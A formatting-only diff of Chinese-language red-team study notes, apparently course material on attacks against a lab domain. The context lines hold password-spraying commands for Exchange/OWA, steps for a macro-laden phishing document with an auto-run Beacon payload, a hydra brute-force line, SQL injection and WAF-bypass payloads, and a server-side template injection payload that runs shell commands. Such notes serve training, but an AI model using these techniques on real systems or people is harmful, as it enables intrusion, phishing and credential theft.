@@ -33,11 +33,13 @@ python3 spoofy.py -d cyberbotic.io
 ```
 
 **发现的子域名示例**:
+
 - `www.cyberbotic.io` — 主站 (可能被Cloudflare代理)
 - `mail.cyberbotic.io` — 邮件服务器 (OWA Exchange)
 - `autodiscover.cyberbotic.io` — Office 365 自动发现
 
 **关键注意**:
+
 - Cloudflare等CDN代理会隐藏真实Web服务器IP
 - SaaS产品需要DNS记录指向服务(如Office 365)
 - 弱SPF/DMARC/DKIM配置可能允许伪造邮件
@@ -45,7 +47,7 @@ python3 spoofy.py -d cyberbotic.io
 ### 1.3 Google Dorks
 
 | 操作符 | 用途 | 示例 |
-|--------|------|------|
+| --------|------|------|
 | `site:` | 限制搜索结果到特定网站 | `site:apple.com` |
 | `intitle:` | 标题中包含指定词 | `intitle:admin` |
 | `inurl:` | URL中包含指定词 | `inurl:admin` |
@@ -91,11 +93,13 @@ gobuster dir --url http://target/ -w /usr/share/wordlists/SecLists/Discovery/Web
 针对多个账户尝试少量常见密码，避免账户锁定。
 
 **常见密码模式**:
+
 - `MonthYear` (August2019)
 - `SeasonYear` (Summer2019)
 - `DayDate` (Tuesday6)
 
 **工具**:
+
 - **MailSniper**: PowerShell工具，针对Exchange/OWA
 - **SprayingToolkit**: Office 365密码喷洒
 
@@ -118,6 +122,7 @@ Invoke-PasswordSprayOWA -ExchHostname mail.cyberbotic.io -UserList valid_users.t
 ### 2.2 Exchange 内部钓鱼
 
 获取邮箱访问后的攻击路径：
+
 1. 搜索含敏感信息的邮件(文档、凭据)
 2. 以被入侵用户身份向同事发送钓鱼邮件
 3. 下载收件箱文档 → 后门处理(宏) → 回复发送
@@ -134,12 +139,14 @@ End Sub
 ```
 
 **文档准备步骤**:
+
 1. 创建宏 → 使用 `AutoOpen` 名称自动触发
 2. 用 Beacon PowerShell payload替换测试命令
 3. 文档检查 → 删除个人信息防止元数据泄露
 4. 保存为 `.doc` 格式 (97-2003)，避免 `.docm` 的宏警告图标
 
 **MOTW (Mark of the Web)**:
+
 - 通过浏览器下载的文件会被标记区域标识符
 - 区域: 0=本地, 1=Intranet, 2=受信任站点, 3=Internet, 4=受限站点
 - MOTW触发额外安全审查(受保护视图、SmartScreen)
@@ -214,7 +221,7 @@ end run
 ### 3.3 钓鱼方法论
 
 | 阶段 | 操作 |
-|------|------|
+| ------|------|
 | 目标枚举 | LinkedIn/Google收集目标信息、邮件格式 |
 | 基础设施 | 域名注册、C2配置、邮箱准备 |
 | 载荷准备 | 木马文档(宏/模板注入/DDE)、HTML走私 |
@@ -263,6 +270,7 @@ hydra -L user.txt -P pass.txt ftp://{target_ip} -t 4
 ```
 
 **密码重置漏洞**:
+
 - 可预测的令牌
 - 令牌过期时间过长
 - 安全问题验证不足
@@ -271,6 +279,7 @@ hydra -L user.txt -P pass.txt ftp://{target_ip} -t 4
 ### 4.3 SQL注入
 
 **注入分类**:
+
 - 报错注入: `AND 1=CONVERT(int, (SELECT @@version))`
 - 联合注入: `UNION ALL SELECT username, password FROM admin`
 - 布尔注入: `AND 1=1` vs `AND 1=2`
@@ -278,6 +287,7 @@ hydra -L user.txt -P pass.txt ftp://{target_ip} -t 4
 - 堆叠注入: `SELECT * FROM users; SELECT * FROM passwd`
 
 **WAF绕过**:
+
 - 注释绕过引号: `admin'--` → `admin--`
 - CONCAT编码: `'admin'` → `CONCAT(0x61, 0x64, 0x6d, 0x69, 0x6e)`
 - URL编码、十六进制编码
@@ -320,7 +330,7 @@ user=admin&pass[$regex]=^c....$
 ### 4.7 模板注入 (SSTI)
 
 | 引擎 | 测试Payload | 利用 |
-|------|------------|------|
+| ------|------------|------|
 | Jinja2 (Python) | `{{7*7}}` → 49 | `{{"".__class__.__mro__[1].__subclasses__()...}}` |
 | Twig (PHP) | `{{7*7}}` → 7777777 | |
 | Pug/Jade (NodeJS) | `#{7*7}` → 49 | `#{root.process.mainModule.require('child_process').spawnSync('ls').stdout}` |
@@ -331,6 +341,7 @@ user=admin&pass[$regex]=^c....$
 ### 4.8 反序列化攻击
 
 **识别方法**:
+
 - 访问源码: 搜索 `serialize()`, `unserialize()`, `pickle.loads()`
 - Cookies检查: Base64编码 → 解码检测序列化格式
 - ASP.NET ViewState: `__VIEWSTATE` 字段
